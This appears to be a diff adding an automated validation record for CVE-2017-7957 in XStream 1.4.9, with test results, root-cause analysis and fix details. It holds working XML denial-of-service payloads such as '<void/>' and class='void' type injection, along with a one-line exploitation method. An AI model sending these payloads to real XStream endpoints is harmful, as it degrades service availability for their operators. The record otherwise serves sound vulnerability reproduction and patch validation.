@@ -1,0 +1,90 @@
+{
+  "validation_id": "de4afa8e-f399-4098-b3f5-779dade84d1f_validation",
+  "blueprint_id": "de4afa8e-f399-4098-b3f5-779dade84d1f",
+  "cve_id": "CVE-2017-7957",
+  "ghsa_id": "GHSA-7hwc-46rm-65jh",
+  "package": "com.thoughtworks.xstream:xstream",
+  "version": "1.4.9",
+
+  "validation_result": "EXPLOITABLE",
+  "score": 0.95,
+  "confidence": "HIGH",
+  "timestamp": "2026-02-07T19:30:00",
+
+  "exploit_script": "CVE-2017-7957_exploit.py",
+  "exit_code": 0,
+
+  "test_results": {
+    "total_tests": 7,
+    "successful": 6,
+    "success_rate": "86%",
+    "tests": [
+      {
+        "name": "baseline_string",
+        "result": "PASS",
+        "description": "Valid string deserialization works - baseline confirmed",
+        "payload": "<string>baseline-test-value</string>",
+        "evidence": "success=true, result_type=java.lang.String"
+      },
+      {
+        "name": "void_element",
+        "result": "PASS",
+        "description": "Primary exploit: <void/> triggers InstantiationException crash",
+        "payload": "<void/>",
+        "evidence": "ConversionException: Cannot construct type, cause-exception: java.lang.InstantiationException, construction-type: void, SunLimitedUnsafeReflectionProvider.newInstance:86"
+      },
+      {
+        "name": "void_wrapper",
+        "result": "FAIL",
+        "description": "java.lang.Void wrapper deserialized successfully (Void is a class, not primitive, so Unsafe can allocate it)",
+        "payload": "<java.lang.Void/>",
+        "evidence": "success=true, result=java.lang.Void@instance - expected behavior, Void class is different from void primitive"
+      },
+      {
+        "name": "type_attr_void",
+        "result": "PASS",
+        "description": "Type attribute injection: class='void' forces void type and crashes",
+        "payload": "<string class='void'>Hello World</string>",
+        "evidence": "ConversionException: Cannot construct type, same InstantiationException path"
+      },
+      {
+        "name": "nested_void_list",
+        "result": "PASS",
+        "description": "Nested void in list crashes during CollectionConverter processing",
+        "payload": "<list><void/></list>",
+        "evidence": "ConversionException at /list/void, CollectionConverter.addCurrentElementToCollection chain"
+      },
+      {
+        "name": "void_map_key",
+        "result": "PASS",
+        "description": "void as map key crashes during MapConverter processing",
+        "payload": "<map><entry><void/><string>value</string></entry></map>",
+        "evidence": "ConversionException at /map/entry/void, MapConverter.putCurrentEntryIntoMap chain"
+      },
+      {
+        "name": "app_survives",
+        "result": "PASS",
+        "description": "App survives void crash - thread-level DoS per request",
+        "payload": "GET /api/health after void crashes",
+        "evidence": "Health check returns status=healthy after multiple void crashes"
+      }
+    ]
+  },
+
+  "vulnerability_analysis": {
+    "vulnerability_triggered": true,
+    "exploitation_method": "Send <void/> XML to any XStream.fromXML() endpoint to cause InstantiationException DoS",
+    "root_cause": "PrimitiveTypePermission.allows(void.class) returns true because void.class.isPrimitive()==true, but SunLimitedUnsafeReflectionProvider.newInstance() calls Unsafe.allocateInstance(void.class) which throws InstantiationException. No special handling for void type.",
+    "impact": "Any endpoint that deserializes untrusted XML via XStream is vulnerable to per-request DoS. The crash is per-thread (app survives) but degrades availability. Multiple attack vectors: direct <void/>, type attribute injection class='void', nested in collections.",
+    "attack_complexity": "LOW - single XML element <void/> is sufficient",
+    "fix_mechanism": "Three-layer fix in 1.4.10: (1) PrimitiveTypePermission excludes void/Void, (2) SunLimitedUnsafeReflectionProvider checks for void before allocateInstance, (3) InternalBlackList converter blocks void/Void at converter level"
+  },
+
+  "vulnerable_functions_coverage": {
+    "com.thoughtworks.xstream.XStream.fromXML": {
+      "covered": true,
+      "evidence": "All 6 test payloads go through fromXML() entry point. Stack traces confirm: XStream.fromXML(XStream.java:1076) -> XStream.fromXML(XStream.java:1085) -> XStream.unmarshal(XStream.java:1214) -> XStream.unmarshal(XStream.java:1230). Five different payload formats all trigger the same crash path through fromXML().",
+      "role": "Entry point for XML deserialization - accepts void element, resolves to void.class, triggers crash in reflection provider"
+    }
+  }
+}
